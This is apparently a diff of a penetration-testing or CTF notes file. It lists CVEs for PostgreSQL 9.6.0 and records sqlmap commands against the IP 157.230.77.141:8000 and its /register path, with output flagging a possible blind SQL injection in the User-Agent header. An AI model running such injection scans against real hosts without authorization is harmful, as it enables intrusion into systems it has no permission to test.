@@ -5,13 +5,12 @@ Found that the group is using:
 
 using cvedetails.com, we see that postgresql 9.6.0 is vulnerable to multiple attacks, including but not limited to: CVE-2016-2193, CVE-2016-0766 (rated 9.0), possible CVE-2016-5424 & possible CVE-2016-7084
 
-
-
 ## metasploit
 
 
 ## sqlmap
-- sqlmap -u "157.230.77.141:8000" --level 5 \n
+- sqlmap -u "157.230.77.141:8000" --level 5
+
 parameter 'User-Agent' appears to be 'MySQL AND boolean-based blind' injectable (with --string="Lezlie Colo")
 
 parameter 'User-Agent' does not seem to be injectable
@@ -30,5 +29,20 @@ parameter 'Host' does not seem to be injectable
 
 heuristic (basic) test shows that URI parameter '#1*' might not be injectable
 
+URI parameter '#1*' does not seem to be injectable
+
+heuristic (basic) test shows that parameter 'User-Agent' might not be injectable
+
+parameter 'User-Agent' does not seem to be injectable
+
+heuristic (basic) test shows that parameter 'Referer' might not be injectable
+
+parameter 'Referer' does not seem to be injectable
+
+heuristic (basic) test shows that parameter 'Host' might not be injectable
+
+
+
+\<run ended\>
 
 - sqlmap -u "157.230.77.141:8000/register" --level 5
